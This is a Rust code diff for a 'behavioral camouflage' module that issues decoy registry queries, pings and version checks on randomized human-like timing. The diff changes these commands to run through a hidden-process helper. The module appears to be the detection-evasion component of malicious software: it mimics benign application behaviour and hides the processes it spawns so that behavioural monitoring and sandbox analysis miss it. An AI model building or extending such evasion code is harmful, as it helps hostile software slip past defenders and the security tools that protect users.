@@ -7,7 +7,7 @@ use std::time::Duration;
 use tokio::time::sleep;
 use rand::{rngs::StdRng, SeedableRng, Rng, seq::SliceRandom};
 use log::{info, debug};
-use std::process::Command;
+use crate::utils::hidden_cmd::hidden_cmd;
 use std::path::Path;
 
 /// Behavioral camouflage controller
@@ -41,7 +41,7 @@ impl BehavioralCamouflage {
         self.legitimate_actions.push(Box::new(|| {
             #[cfg(windows)]
             {
-                let _ = std::process::Command::new("reg")
+                let _ = hidden_cmd("reg")
                     .args(&["query", "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer"])
                     .output();
             }
@@ -49,7 +49,7 @@ impl BehavioralCamouflage {
         
         // Network connectivity checks (legitimate)
         self.legitimate_actions.push(Box::new(|| {
-            let _ = std::process::Command::new("ping")
+            let _ = hidden_cmd("ping")
                 .args(&["-n", "1", "8.8.8.8"])
                 .output();
         }));
@@ -123,7 +123,7 @@ impl BehavioralCamouflage {
         // Check Windows version (legitimate behavior)
         #[cfg(windows)]
         {
-            let _ = Command::new("cmd")
+            let _ = hidden_cmd("cmd")
                 .args(&["/c", "ver"])
                 .output();
         }
@@ -148,7 +148,7 @@ impl BehavioralCamouflage {
         // Simulate reading user preferences from registry
         #[cfg(windows)]
         {
-            let _ = Command::new("reg")
+            let _ = hidden_cmd("reg")
                 .args(&["query", "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Themes"])
                 .output();
         }
@@ -172,7 +172,7 @@ impl BehavioralCamouflage {
             
             #[cfg(windows)]
             {
-                let _ = Command::new("ping")
+                let _ = hidden_cmd("ping")
                     .args(&["-n", "1", "-w", "1000", host])
                     .output();
             }
@@ -189,7 +189,8 @@ impl BehavioralCamouflage {
         Fut: std::future::Future<Output = ()>,
     {
         let mut rng = StdRng::from_entropy();
-        let pattern = self.timing_patterns.choose(&mut rng).unwrap();
+        let default_pat = vec![100u64];
+        let pattern = self.timing_patterns.choose(&mut rng).unwrap_or(&default_pat);
         
         for (i, operation) in operations.into_iter().enumerate() {
             // Apply human-like timing
@@ -274,11 +275,11 @@ pub fn perform_legitimate_file_operations() {
 #[cfg(windows)]
 pub fn perform_legitimate_registry_operations() {
     // Query standard registry keys that normal applications access
-    let _ = Command::new("reg")
+    let _ = hidden_cmd("reg")
         .args(&["query", "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run"])
         .output();
         
-    let _ = Command::new("reg")
+    let _ = hidden_cmd("reg")
         .args(&["query", "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion"])
         .output();
 }
